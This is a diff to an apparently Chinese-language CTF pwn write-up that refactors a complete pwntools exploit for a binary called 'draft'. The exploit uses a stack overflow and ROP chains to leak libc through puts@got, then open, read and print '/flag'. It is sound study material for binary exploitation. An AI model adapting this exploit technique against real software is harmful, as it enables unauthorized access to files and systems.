@@ -152,91 +152,58 @@ padding(88)
 完整 exp：
 
 ```python
-import time
+#!/usr/bin/env python3
+import sys
+
 from pwn import *
 
 context.arch = 'amd64'
-context.log_level = 'info'
+elf = ELF('./draft', checksec=False)
+libc = ELF('./libc.so.6', checksec=False)
 
-BIN = './draft'
-LIB = './libc.so.6'
+p = remote(sys.argv[1], int(sys.argv[2])) if args.REMOTE else process('./draft')
 
-elf = ELF(BIN, checksec=False)
-libc = ELF(LIB, checksec=False)
-
-POP_RDI = 0x401176
-POP_RSI = 0x40117B
-POP_RDX = 0x401180
+POP_RDI, POP_RSI, POP_RDX = 0x401176, 0x40117b, 0x401180
 OFFSET = 0x50 + 8
 SCRATCH = 0x404800
-
-PUTS_GOT = elf.got['puts']
-WRITE_PLT = elf.plt['write']
-MAIN = 0x401371
-
-PROMPT = "note> ".encode()
 DIAG = "[诊断] 超出缓冲区，校验失败，转储现场：".encode()
 
 
-def start():
-    if args.REMOTE:
-        return remote(sys.argv[1], int(sys.argv[2]))
-    return process(BIN)
+def dump():
+    p.recvn(0x40)
+    p.recvline()
 
 
-def recv_dump(io):
-    io.recvn(0x40)
-    io.recvline()
+# 第一轮：write(1, puts@got, 8) 泄 libc，然后回 main
+p.recvuntil(b'note> ')
+p.sendline(
+    b'A' * OFFSET
+    + p64(POP_RDI) + p64(1)
+    + p64(POP_RSI) + p64(elf.got['puts'])
+    + p64(POP_RDX) + p64(8)
+    + p64(elf.plt['write'])
+    + p64(0x401371)
+)
+p.recvuntil(DIAG)
+dump()
+libc.address = u64(p.recvn(8)) - libc.sym['puts']
 
-
-io = start()
-io.recvuntil(PROMPT)
-
-payload = b'A' * OFFSET
-payload += p64(POP_RDI) + p64(1)
-payload += p64(POP_RSI) + p64(PUTS_GOT)
-payload += p64(POP_RDX) + p64(8)
-payload += p64(WRITE_PLT)
-payload += p64(MAIN)
-io.sendline(payload)
-
-io.recvuntil(DIAG)
-recv_dump(io)
-libc.address = u64(io.recvn(8)) - libc.symbols['puts']
-log.success(f"libc base = {hex(libc.address)}")
-
-OPEN = libc.symbols['open']
-READ = libc.symbols['read']
-WRITE = libc.symbols['write']
-
-io.recvuntil(PROMPT)
-
+# 第二轮：open("/flag") -> read -> write
+p.recvuntil(b'note> ')
 rop = b'A' * OFFSET
-rop += p64(POP_RDI) + p64(0)
-rop += p64(POP_RSI) + p64(SCRATCH)
-rop += p64(POP_RDX) + p64(6)
-rop += p64(READ)
-rop += p64(POP_RDI) + p64(SCRATCH)
-rop += p64(POP_RSI) + p64(0)
-rop += p64(POP_RDX) + p64(0)
-rop += p64(OPEN)
-rop += p64(POP_RDI) + p64(3)
-rop += p64(POP_RSI) + p64(SCRATCH)
-rop += p64(POP_RDX) + p64(0x100)
-rop += p64(READ)
-rop += p64(POP_RDI) + p64(1)
-rop += p64(POP_RSI) + p64(SCRATCH)
-rop += p64(POP_RDX) + p64(0x100)
-rop += p64(WRITE)
-rop += p64(POP_RDI) + p64(0)
-rop += p64(libc.symbols['exit'])
+rop += p64(POP_RDI) + p64(0) + p64(POP_RSI) + p64(SCRATCH) + p64(POP_RDX) + p64(6) + p64(libc.sym['read'])
+rop += p64(POP_RDI) + p64(SCRATCH) + p64(POP_RSI) + p64(0) + p64(POP_RDX) + p64(0) + p64(libc.sym['open'])
+rop += p64(POP_RDI) + p64(3) + p64(POP_RSI) + p64(SCRATCH) + p64(POP_RDX) + p64(0x100) + p64(libc.sym['read'])
+rop += p64(POP_RDI) + p64(1) + p64(POP_RSI) + p64(SCRATCH) + p64(POP_RDX) + p64(0x100) + p64(libc.sym['write'])
 
-io.sendline(rop)
-io.recvuntil(DIAG)
-recv_dump(io)
-io.send(b"/flag\x00")
+p.sendline(rop)
+p.recvuntil(DIAG)
+dump()
+p.send(b'/flag\x00')          # 不能 sendline，带换行 open 会失败
 
-print(io.recvall(timeout=3).decode(errors="replace"), end='')
+out = p.recvall(timeout=3)
+print(out.split(b'\x00')[0].decode(errors='replace'), end='')
+
 ```
 
 跑一下：
